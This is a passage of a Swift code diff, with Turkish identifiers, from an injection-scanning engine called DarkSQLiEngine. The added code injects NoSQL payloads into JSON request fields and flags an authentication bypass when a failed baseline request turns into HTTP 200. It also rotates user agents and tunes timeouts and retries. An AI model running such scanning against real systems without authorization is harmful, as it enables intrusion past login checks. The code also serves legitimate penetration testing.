+                                                  temelBilesenler: temelBilesenler, yapilandirma: yapilandirma),
+              let taban = await istekGonderDetayli(tabanIstek, yapilandirma: yapilandirma) else { return nil }
+
+        for aday in noSqlPayloadlari {
+            if Task.isCancelled { return nil }
+            guard let govde = jsonAlaniNoSqlDegeriyleGuncelle(yapilandirma.jsonGovdesi, anahtar: nokta.ad, deger: aday.deger) else { continue }
+            var yeniYapilandirma = yapilandirma
+            yeniYapilandirma.jsonGovdesi = govde
+            guard let istek = istekUretVeDoldur(nokta: nokta, yeniDeger: nokta.orijinalDeger,
+                                                 temelBilesenler: temelBilesenler, yapilandirma: yeniYapilandirma) else { continue }
+            guard let sonuc = await istekGonderDetayli(istek, yapilandirma: yeniYapilandirma) else { continue }
+            durumKoduIzle(sonuc.durumKodu)
+
+            let tabanBasarisiz = taban.durumKodu == 401 || taban.durumKodu == 403 || taban.durumKodu >= 400
+            if tabanBasarisiz && sonuc.durumKodu == 200 {
+                return SQLiFinding(parametre: nokta.ad, konum: nokta.tur.rawValue,
+                                    tip: "Olası NoSQL Injection (kimlik doğrulama atlatma)",
+                                    detay: "Taban istek HTTP \(taban.durumKodu) döndü, \(aday.ad) payload'ı HTTP 200 aldı",
+                                    risk: "Yüksek", dbms: "NoSQL (MongoDB tarzı)", payload: aday.ad)
+            }
+        }
+        return nil
+    }
+
+    private func jsonAlaniNoSqlDegeriyleGuncelle(_ govde: String, anahtar: String, deger: Any) -> String? {
+        guard let veri = govde.data(using: .utf8),
+              var nesne = try? JSONSerialization.jsonObject(with: veri) as? [String: Any] else { return nil }
+        nesne[anahtar] = deger
+        guard JSONSerialization.isValidJSONObject(nesne),
+              let yeniVeri = try? JSONSerialization.data(withJSONObject: nesne),
+              let yeniMetin = String(data: yeniVeri, encoding: .utf8) else { return nil }
+        return yeniMetin
     }
 
     // MARK: - İstek oluşturma
@@ -567,8 +918,8 @@ actor DarkSQLiEngine {
 
         guard let url = bilesenler.url else { return nil }
         var istek = URLRequest(url: url)
-        istek.timeoutInterval = 15
-        istek.setValue(kullaniciAjanlari.randomElement() ?? "DarkTools-SQLi/2.2", forHTTPHeaderField: "User-Agent")
+        istek.timeoutInterval = 10
+        istek.setValue(kullaniciAjanlari.randomElement() ?? "DarkTools-SQLi/2.3", forHTTPHeaderField: "User-Agent")
 
         for (ad, deger) in basliklar { istek.setValue(deger, forHTTPHeaderField: ad) }
 
@@ -632,7 +983,7 @@ actor DarkSQLiEngine {
     // MARK: - Ağ yardımcıları
 
     private func istekGonderDetayli(_ istek: URLRequest?, yapilandirma: SQLiHedefYapilandirma,
-                                     denemeSayisi: Int = 2) async -> (govde: String, durumKodu: Int, basliklar: [String: String])? {
+                                     denemeSayisi: Int = 1) async -> (govde: String, durumKodu: Int, basliklar: [String: String])? {
         guard let istek else { return nil }
         guard let oturum = secilenOturum(yapilandirma.proxy) else { return nil }
 
